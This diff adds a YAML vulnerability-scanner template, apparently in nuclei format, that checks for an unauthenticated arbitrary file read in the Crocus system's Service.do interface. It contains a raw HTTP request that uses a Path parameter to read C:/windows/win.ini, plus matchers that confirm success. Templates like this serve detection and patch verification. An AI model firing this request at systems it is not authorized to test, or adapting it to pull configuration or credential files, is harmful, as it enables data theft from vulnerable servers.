@@ -1,0 +1,37 @@
+id: crocus-lfi
+name: Crocus system Service.do - Arbitrary File Read
+author: pussycat0x
+severity: high
+description: There is an arbitrary file reading vulnerability in the Service.do interface of Ruiming Technology's Crocus system. An unauthenticated remote attacker can use this vulnerability to read important system files (such as database configuration files, system configuration files), database configuration files, etc. This leaves the website in an extremely unsafe state.
+tags:
+- crocus
+- lfi
+- vuln
+- nuclei
+references:
+- https://github.com/wy876/POC/blob/main/%E9%94%90%E6%98%8E%E6%8A%80%E6%9C%AFCrocus%E7%B3%BB%E7%BB%9FService.do%E4%BB%BB%E6%84%8F%E6%96%87%E4%BB%B6%E8%AF%BB%E5%8F%96%E6%BC%8F%E6%B4%9E.md
+info:
+  cwe-id: CWE-22
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET /Service.do?Action=Download&Path=C:/windows/win.ini HTTP/1.1
+
+    Host: {{Host}}
+
+    X-Requested-With: XMLHttpRequest
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - bit app support
+    - fonts
+    - extensions
+  - type: status
+    status:
+    - 200
